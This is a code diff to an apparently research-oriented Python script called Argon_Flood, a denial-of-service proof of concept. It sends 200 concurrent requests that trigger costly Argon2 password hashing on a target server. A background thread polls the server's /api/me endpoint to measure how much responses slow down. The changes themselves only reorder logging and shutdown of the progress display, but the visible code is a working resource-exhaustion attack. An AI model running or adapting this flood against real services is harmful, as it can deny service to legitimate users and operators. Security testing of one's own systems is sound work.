@@ -111,7 +111,7 @@ def Argon_Flood():
   async def DoS_PoC():
     N = 200
     limits = httpx.Limits(max_connections=N, max_keepalive_connections=N)
-    timeout = httpx.Timeout(60.0)  # Argon2 caro puede tardar más de los 5s por defecto
+    timeout = httpx.Timeout(60.0)
 
     async def attack(client, i):
         email = f"ArgonFlood-{i}@ArgonFlood.com"
@@ -124,15 +124,17 @@ def Argon_Flood():
         t0 = time.perf_counter()
         results = await asyncio.gather(*[attack(client, i) for i in range(N)], return_exceptions=True)
         total = time.perf_counter() - t0
-        log.warning(f"Total: {total:.2f}s for {N} concurrent requests.")
-        for res in results[:10]:
-            if isinstance(res, Exception):
-                log.info(f"Error: {res}")
-            else:
-                status, elapsed = res # type: ignore
-                log.info(f"Status Code: {status}")
-                log.info(f"Elapsed Time: {elapsed:.2f}s")
-    stop_event.set()
+
+    stop_event.set()           # corta el watcher YA
+    argon.success(f"\033[92mArgonFlood PoC finished ({total:.2f}s for {N} requests)\033[0m")  # cierra el spinner YA
+
+    for res in results[:10]:
+        if isinstance(res, Exception):
+            log.info(f"Error: {res}")
+        else:
+            status, elapsed = res  # type: ignore
+            log.info(f"Status Code: {status}")
+            log.info(f"Elapsed Time: {elapsed:.2f}s")
 
   def User_Stats():
     argon_session = requests.Session()
@@ -142,14 +144,13 @@ def Argon_Flood():
         r = argon_session.get(f"http://{URL}:8080/api/me")
         log.info(f"User Response Time Stats: {r.elapsed.total_seconds():.4f}s")
       except requests.RequestException as e:
-        argon.failure(f"Error: {e}")
+        log.info(f"Error: {e}")
       stop_event.wait(0.5)
 
   t = threading.Thread(target=User_Stats, daemon=True)
   t.start()
   asyncio.run(DoS_PoC())
   t.join(timeout=2)
-  argon.success("\033[92mArgonFlood PoC finished\033[0m")
 
 if __name__ == "__main__":
   print_banner()
